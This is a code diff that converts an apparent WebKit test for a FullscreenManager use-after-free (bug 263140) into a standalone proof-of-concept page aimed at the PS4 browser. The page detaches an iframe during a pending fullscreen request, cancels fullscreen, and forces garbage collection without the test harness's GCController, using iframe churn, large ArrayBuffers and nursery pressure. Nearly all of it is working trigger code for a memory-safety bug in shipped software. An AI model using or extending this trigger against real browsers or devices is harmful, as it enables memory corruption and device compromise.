@@ -1,5 +1,27 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>FullscreenManager UAF — PS4</title>
+</head>
+<body>
+
+<p>webkit.org/b/263140 — FullscreenManager::requestFullscreenForElement UAF</p>
+<button id="btn">Run (user gesture required)</button>
+<pre id="log"></pre>
+
 <script>
+function log(s) {
+    document.getElementById('log').textContent += s + '\n';
+}
+
+// GC sem GCController
+// GC mais eficaz para coletar JSDOMWindow de iframe detachado
+
 function gc() {
+    // 1. Iframes — alvo direto: cria novos JSGlobalObjects, força o JSC
+    //    a sweepear os antigos (incluindo o JSDOMWindow do nosso iframe).
+    //    É o único método que pressiona especificamente a lista de
+    //    JSGlobalObjects do VM — exatamente o que precisamos coletar.
     for (var i = 0; i < 10; i++) {
         try {
             var f = document.createElement('iframe');
@@ -7,28 +29,57 @@ function gc() {
             document.body.removeChild(f);
         } catch(e) {}
     }
+
+    // 2. ArrayBuffers grandes — memória externa ao heap JSC.
+    //    O GC é forçado a rodar uma coleta Full (não só nursery)
+    //    quando a memória externa acumulada passa de um threshold.
+    //    É o método mais confiável para triggerar CollectionScope::Full.
     var bufs = [];
     for (var i = 0; i < 30; i++) {
-        try { bufs.push(new ArrayBuffer(1024 * 1024 * 2)); }
+        try { bufs.push(new ArrayBuffer(1024 * 1024 * 2)); } // 2MB cada
         catch(e) { break; }
     }
     bufs = null;
+
+    // 3. Pressão de pequenos objetos — flush do nursery (Eden space).
+    //    Garante que objetos jovens sejam promovidos ou coletados,
+    //    abrindo espaço para a coleta Full chegar nos objetos velhos.
+    (function nurseryFlush() {
+        var a = [];
+        for (var i = 0; i < 50000; i++) a.push({});
+    })();
 }
 
+// Substitui runWithKeyDown do teste original — botão provê o gesto de usuário
+// necessário para consumeTransientActivation() em requestFullscreenForElement L113
 document.getElementById('btn').onclick = function() {
+    log('--- run ---');
+
     var iframe = document.body.appendChild(document.createElement('iframe'));
     var div = iframe.contentDocument.body.appendChild(document.createElement('div'));
 
+    // requestFullscreen() enfileira Task-A com DeferredPromise no contentDoc.eventLoop()
     div.requestFullscreen().catch(function(error) {
-        document.getElementById('log').textContent += 'catch: ' + error + '\n';
+        // Roda após promise->reject() em failedPreflights L91
+        log('catch: ' + error);
     });
 
     var contentDocument = iframe.contentDocument;
+
+    // Desconecta div → Task-A vai encontrar isConnected()==false → failedPreflights()
     document.body.removeChild(iframe);
 
     setTimeout(function() {
+        // webkitCancelFullScreen: zera m_pendingFullscreenElement / m_pendingPromise
         contentDocument.webkitCancelFullScreen();
+
+        // Substitui GCController.collect() do teste original
         gc();
+
+        log('done');
     }, 0);
 };
 </script>
+
+</body>
+</html>
